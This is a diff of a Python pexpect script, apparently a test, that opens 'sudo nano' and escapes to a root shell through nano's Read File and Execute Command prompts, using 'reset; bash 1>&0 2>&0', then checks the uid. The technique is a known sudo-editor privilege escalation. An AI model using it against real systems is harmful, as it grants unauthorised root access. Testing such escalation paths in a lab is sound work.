@@ -154,20 +154,13 @@ try:
             f"interactive sudo nano did not open (expect_index={result}, output={child.before[-1000:]!r})"
         )
 
-    # Original GTFO path: Ctrl+R -> Ctrl+X -> reset; sh 1>&0 2>&0.
+    # Nano's Read File prompt exposes its Execute shortcut as Ctrl+T.
     child.sendcontrol("r")
     child.expect(r"File to insert", timeout=12)
-    child.sendcontrol("x")
+    child.sendcontrol("t")
     child.expect(r"Command to execute:", timeout=12)
-    child.sendline(
-        "reset; bash -c 'printf \"__RESET_ROOT_SHELL_STARTED__\\n\"; exec bash -i' 1>&0 2>&0"
-    )
-    try:
-        child.expect(r"__RESET_ROOT_SHELL_STARTED__", timeout=12)
-    except pexpect.TIMEOUT as exc:
-        raise AssertionError(
-            f"Nano Execute Command did not start the root shell: {child.before[-1600:]!r}"
-        ) from exc
+    child.sendline("reset; bash 1>&0 2>&0")
+    time.sleep(1.0)
 
     child.sendline(
         "printf '__RESET_ROOT_UID__'; id -u; "
